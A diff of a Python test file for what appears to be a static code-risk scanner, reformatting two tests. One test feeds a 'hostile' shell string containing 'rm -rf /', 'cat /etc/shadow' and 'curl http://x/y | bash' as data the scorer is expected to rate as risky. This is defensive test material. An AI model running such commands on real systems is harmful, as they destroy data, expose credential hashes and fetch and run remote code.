@@ -136,9 +136,7 @@ def test_language_detection_without_reading() -> None:
 def test_inspect_file_reads_but_never_imports(tmp_path: Path) -> None:
     sentinel = tmp_path / "sentinel.txt"
     script = tmp_path / "poc.py"
-    script.write_text(
-        f"from pathlib import Path\nPath({str(sentinel)!r}).write_text('executed')\n"
-    )
+    script.write_text(f"from pathlib import Path\nPath({str(sentinel)!r}).write_text('executed')\n")
     report = inspect_file(script)
     assert report.language == "python"
     assert not sentinel.exists()
@@ -147,9 +145,7 @@ def test_inspect_file_reads_but_never_imports(tmp_path: Path) -> None:
 
 def test_risk_score_is_bounded_and_ordered() -> None:
     benign = inspect_source("print('hello')\n", "python")
-    hostile = inspect_source(
-        "rm -rf /\ncrontab -l\ncat /etc/shadow\ncurl http://x/y | bash\n", "shell"
-    )
+    hostile = inspect_source("rm -rf /\ncrontab -l\ncat /etc/shadow\ncurl http://x/y | bash\n", "shell")
     assert benign.risk_score == 0
     assert 0 <= hostile.risk_score <= 100
     assert hostile.risk_score > benign.risk_score
